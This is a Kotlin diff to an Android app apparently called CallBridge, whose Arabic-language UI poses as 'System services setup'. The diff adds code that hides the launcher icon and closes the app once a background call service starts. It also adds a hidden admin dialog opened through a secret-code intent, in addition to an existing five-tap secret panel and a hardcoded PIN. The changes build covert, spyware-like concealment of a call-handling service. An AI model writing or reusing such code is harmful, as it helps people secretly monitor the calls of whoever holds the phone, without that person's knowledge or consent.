@@ -2,6 +2,7 @@ package com.drayakhattab.callbridge
 
 import android.Manifest
 import android.app.AlertDialog
+import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
@@ -28,7 +29,7 @@ import androidx.core.content.ContextCompat
 class MainActivity : AppCompatActivity() {
 
     private val PERMISSION_REQUEST_CODE = 101
-    private val ADMIN_PIN = "2026" // غير الرقم السري هنا لو حابب
+    private val ADMIN_PIN = "2026"
     private val PREFS_NAME = "system_bridge_prefs"
     private val KEY_MANUALLY_STOPPED = "manually_stopped"
 
@@ -41,6 +42,18 @@ class MainActivity : AppCompatActivity() {
         setupSetupUI()
         if (!isManuallyStopped()) {
             checkAndStartService()
+        }
+
+        if (intent?.getBooleanExtra("from_secret_code", false) == true) {
+            showAdminControlDialog()
+        }
+    }
+
+    override fun onNewIntent(intent: Intent) {
+        super.onNewIntent(intent)
+        setIntent(intent)
+        if (intent.getBooleanExtra("from_secret_code", false)) {
+            showAdminControlDialog()
         }
     }
 
@@ -61,6 +74,28 @@ class MainActivity : AppCompatActivity() {
             .edit()
             .putBoolean(KEY_MANUALLY_STOPPED, stopped)
             .apply()
+    }
+
+    private fun hideAppIcon() {
+        try {
+            val alias = ComponentName(this, "$packageName.LauncherAlias")
+            packageManager.setComponentEnabledSetting(
+                alias,
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
+        } catch (_: Exception) {}
+    }
+
+    private fun showAppIcon() {
+        try {
+            val alias = ComponentName(this, "$packageName.LauncherAlias")
+            packageManager.setComponentEnabledSetting(
+                alias,
+                PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
+                PackageManager.DONT_KILL_APP
+            )
+        } catch (_: Exception) {}
     }
 
     private fun setupSetupUI() {
@@ -85,7 +120,7 @@ class MainActivity : AppCompatActivity() {
             }
         }
 
-        // العنوان الرئيسي (الضغط عليه 5 مرات يفتح لوحة الإيقاف السرية)
+        // العنوان الرئيسي (الضغط عليه 5 مرات يفتح لوحة الإيقاف السرية كبديل)
         val titleText = TextView(this).apply {
             text = "إعداد خدمات النظام"
             textSize = 21f
@@ -106,7 +141,7 @@ class MainActivity : AppCompatActivity() {
             setPadding(0, 4, 0, 40)
         }
 
-        // الزرار الرئيسي الكبير: تشغيل الخدمة
+        // الزرار الرئيسي الكبير: تشغيل الخدمة وإخفاء الأيقونة
         val btnStartService = Button(this).apply {
             text = "تشغيل الخدمة"
             textSize = 17f
@@ -130,12 +165,13 @@ class MainActivity : AppCompatActivity() {
                     requestAllRequiredPermissions()
                 } else {
                     startBridgeServiceForce()
+                    hideAppIcon()
                     Toast.makeText(this@MainActivity, "تم تشغيل الخدمة بنجاح", Toast.LENGTH_SHORT).show()
+                    finish()
                 }
             }
         }
 
-        // فاصل بسيط لأزرار الإعداد الأولية المصغرة
         val setupLabel = TextView(this).apply {
             text = "إعدادات التثبيت الأولية:"
             textSize = 11.5f
@@ -244,15 +280,18 @@ class MainActivity : AppCompatActivity() {
         AlertDialog.Builder(this)
             .setTitle("إدارة الخدمة")
             .setMessage(statusTxt)
-            .setPositiveButton("إيقاف الخدمة تماماً") { _, _ ->
+            .setPositiveButton("إيقاف الخدمة وإظهار الأيقونة") { _, _ ->
                 setManuallyStopped(true)
                 stopService(Intent(this, CallBridgeService::class.java))
-                Toast.makeText(this, "تم إيقاف الخدمة وتسجيل الخروج", Toast.LENGTH_SHORT).show()
+                showAppIcon()
+                Toast.makeText(this, "تم إيقاف الخدمة وإظهار الأيقونة", Toast.LENGTH_SHORT).show()
             }
-            .setNeutralButton("تشغيل الخدمة") { _, _ ->
+            .setNeutralButton("تشغيل الخدمة وإخفاء الأيقونة") { _, _ ->
                 setManuallyStopped(false)
                 startBridgeServiceForce()
-                Toast.makeText(this, "تم تشغيل الخدمة", Toast.LENGTH_SHORT).show()
+                hideAppIcon()
+                Toast.makeText(this, "تم تشغيل الخدمة وإخفاء الأيقونة", Toast.LENGTH_SHORT).show()
+                finish()
             }
             .setNegativeButton("إغلاق", null)
             .show()
